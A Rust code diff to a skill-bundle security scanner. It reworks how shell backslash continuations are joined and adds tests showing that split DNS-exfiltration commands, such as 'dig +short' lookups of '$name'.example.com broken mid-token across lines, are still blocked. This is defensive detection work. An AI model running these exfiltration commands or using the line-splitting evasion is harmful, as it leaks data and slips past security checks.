@@ -970,25 +970,52 @@ impl SkillGuard {
     }
 }
 
-/// Joins physical lines ending in an unescaped trailing `\` (outside whole-line `#` comments)
-/// into logical shell lines.
+/// Joins POSIX shell `\`+newline continuations without inserting whitespace, respecting
+/// single-quoted spans and `#` comments and rejecting trailing spaces after `\`.
 fn join_backslash_continuations(lines: &[&str]) -> Vec<String> {
-    let mut logical = Vec::new();
-    let mut current = String::new();
+    let (mut logical, mut current) = (Vec::new(), String::new());
+    let (mut in_single, mut in_double) = (false, false);
     for &line in lines {
-        let trimmed = line.trim_end();
-        let trailing_slashes = trimmed.bytes().rev().take_while(|&b| b == b'\\').count();
-        let continues = !trimmed.trim_start().starts_with('#') && trailing_slashes % 2 == 1;
+        let raw = line.strip_suffix('\r').unwrap_or(line);
+        let (continues, next_single, next_double) =
+            scan_shell_continuation(raw, in_single, in_double);
+        in_single = next_single;
+        in_double = next_double;
         if continues {
-            current.push_str(&trimmed[..trimmed.len() - 1]);
-            current.push(' ');
+            current.push_str(&raw[..raw.len() - 1]);
         } else {
-            current.push_str(line);
+            current.push_str(raw);
             logical.push(std::mem::take(&mut current));
         }
     }
     logical.extend((!current.is_empty()).then_some(current));
     logical
+}
+
+fn scan_shell_continuation(
+    raw: &str,
+    mut in_single: bool,
+    mut in_double: bool,
+) -> (bool, bool, bool) {
+    let mut escaped = false;
+    for b in raw.bytes() {
+        if in_single {
+            if b == b'\'' {
+                in_single = false;
+            }
+        } else if escaped {
+            escaped = false;
+        } else if b == b'\\' {
+            escaped = true;
+        } else if b == b'"' {
+            in_double = !in_double;
+        } else if !in_double && b == b'\'' {
+            in_single = true;
+        } else if !in_double && b == b'#' {
+            return (false, false, false);
+        }
+    }
+    (escaped, in_single, in_double)
 }
 
 fn scan_pattern_matches_line(regex: &Regex, id: &str, line: &str, continued: bool) -> bool {
@@ -1554,14 +1581,27 @@ mod tests {
             .expect_err("dns_exfil on a subsequent line must block strict bundle scan");
         assert!(matches!(dns_err, SkillError::GuardViolation(msg) if msg.contains("DNS")));
 
-        // Backslash-continued DNS exfiltration command is caught in strict mode.
-        let split_dns_err = guard
+        // Backslash-continued DNS exfiltration command is caught in strict mode,
+        // including mid-token continuations without synthetic whitespace.
+        for script in [
+            "dig +short \\\n  \"$name\".example.com\n",
+            "d\\\nig +short \"$name\".example.com\n",
+        ] {
+            let split_dns_err = guard
+                .scan_security_only(&probe("scripts/split_dns.sh", script))
+                .expect_err("backslash-continued dns_exfil must block strict bundle scan");
+            assert!(
+                matches!(split_dns_err, SkillError::GuardViolation(msg) if msg.contains("DNS"))
+            );
+        }
+
+        // Trailing space after `\` does NOT continue the line in POSIX shell.
+        assert!(guard
             .scan_security_only(&probe(
-                "scripts/split_dns.sh",
-                "dig +short \\\n  \"$name\".example.com\n",
+                "scripts/no_cont.sh",
+                "d\\ \nig +short \"$name\".example.com\n",
             ))
-            .expect_err("backslash-continued dns_exfil must block strict bundle scan");
-        assert!(matches!(split_dns_err, SkillError::GuardViolation(msg) if msg.contains("DNS")));
+            .is_ok());
     }
 
     /// Forcing each list panics if any built-in pattern fails to compile.
